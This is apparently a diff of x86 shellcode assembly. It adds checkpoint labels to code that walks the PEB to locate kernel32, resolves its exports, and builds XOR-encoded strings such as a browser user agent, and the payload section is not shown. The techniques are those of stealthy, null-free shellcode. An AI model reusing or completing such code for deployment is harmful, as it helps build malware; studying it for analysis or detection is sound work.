@@ -140,12 +140,14 @@ main:
     mov  ecx, 0x01010301
     xor  ecx, 0x01010101
     sub  esp, ecx
+ckpt_stack_ready:
 
     ; Bootstrap: find kernel32 via PEB walk
     call find_module
     call get_export_directory
     call get_export_tables
     call save_export_context
+ckpt_peb_done:
 
 ; -- kernel32.dll (peb) --------------------------------------------
 
@@ -282,6 +284,8 @@ main:
     mov  [ebp-0x40], eax
     add  esp, 0x14
 
+ckpt_api_ready:
+
 ; -- String Construction --
 
 ; --- user_agent: "Mozilla/5.0" (mov) ---
@@ -335,9 +339,13 @@ main:
     xor  eax, 0x01010101  ; decode -> 0x00747874
     mov  [edi+0x8], eax
 
+ckpt_strings_done:
+
 ; -- Structure Initialization --
 
 ; (no structures)
+
+ckpt_structs_done:
 
 ; -- Payload --
 
